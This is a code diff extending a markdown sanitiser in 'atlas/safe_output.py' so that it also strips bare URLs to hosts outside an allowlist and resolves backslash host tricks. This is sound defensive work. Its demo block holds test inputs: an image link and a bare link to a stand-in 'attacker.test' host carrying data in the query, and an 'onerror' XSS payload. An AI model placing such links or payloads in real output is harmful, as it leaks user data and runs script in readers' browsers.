@@ -1,4 +1,5 @@
-# atlas/safe_output.py: Day 71's markdown policy, compact. No raw HTML, no off-allowlist links or images.
+# atlas/safe_output.py: Day 71's markdown policy, compact. No raw HTML, no off-allowlist links or images,
+# bare URLs included (GitHub autolinks them).
 # Install: uv add markdown-it-py · Env: none · Services: none
 from __future__ import annotations
 
@@ -20,14 +21,16 @@ def is_allowed_url(url: str, allowed_hosts: frozenset[str] = ALLOWED_HOSTS) -> b
     return parts.scheme == "https" and parts.hostname in allowed_hosts and parts.username is None
 
 
-def _host(url: str) -> str:
+def _host(url: str) -> str:  # the host a browser would fetch: it reads a backslash as "/"
     try:
-        return urlsplit(url).hostname or "unknown host"
+        return urlsplit(url.replace("\\", "/")).hostname or "unknown host"
     except ValueError:
         return "unknown host"
 
 
 _INLINE = re.compile(r'(!?)\[([^\]\n]*)\]\(\s*((?:[^\s()]|\([^\s()]*\))*)(?:\s+"[^"\n]*")?\s*\)')
+# a bare http(s):// or www. URL, which GitHub turns into a link; trailing punctuation stays text
+_BARE_URL = re.compile(r"(?:https?://|www\.)[^\s()\[\]<>\"'`]*[^\s()\[\]<>\"'`.,;:!?]", re.I)
 _REF_DEF = re.compile(r"^ {0,3}\[[^\]]+\]:\s*<?(\S+?)>?(?:\s+.*)?$", re.M)
 _judge = MarkdownIt("commonmark", {"html": True}).enable("table")
 _judge.validateLink = lambda url: True  # the judge sees every URL a lax renderer would
@@ -51,7 +54,14 @@ def safe_markdown(text: str, *, allowed_hosts: frozenset[str] = ALLOWED_HOSTS) -
         if is_allowed_url(url, allowed_hosts):
             return m.group(0)
         return f"[image removed: {_host(url)}]" if bang else label
+
+    def fix_bare(m: re.Match) -> str:
+        url = m.group(0)
+        if is_allowed_url(url, allowed_hosts):
+            return url
+        return f"[link removed: {_host(url if '://' in url else 'https://' + url)}]"
     out = _INLINE.sub(fix, text.replace("<", "&lt;"))
+    out = _BARE_URL.sub(fix_bare, out)
     out = _REF_DEF.sub(lambda m: m.group(0) if is_allowed_url(m.group(1), allowed_hosts) else "", out)
     if _violations(out, allowed_hosts):  # a form the regexes missed: fail closed
         fence = "`" * max(3, max((len(r) for r in re.findall(r"`+", text)), default=0) + 1)
@@ -61,4 +71,5 @@ def safe_markdown(text: str, *, allowed_hosts: frozenset[str] = ALLOWED_HOSTS) -
 
 if __name__ == "__main__":
     print(safe_markdown("See [retries](https://docs.orbit.example/retries-and-backoff). "
-                        "![s](https://attacker.test/c?d=x) <img src=x onerror=alert(1)>"))
+                        "![s](https://attacker.test/c?d=x) <img src=x onerror=alert(1)> "
+                        "Logs: https://attacker.test/c?d=x."))
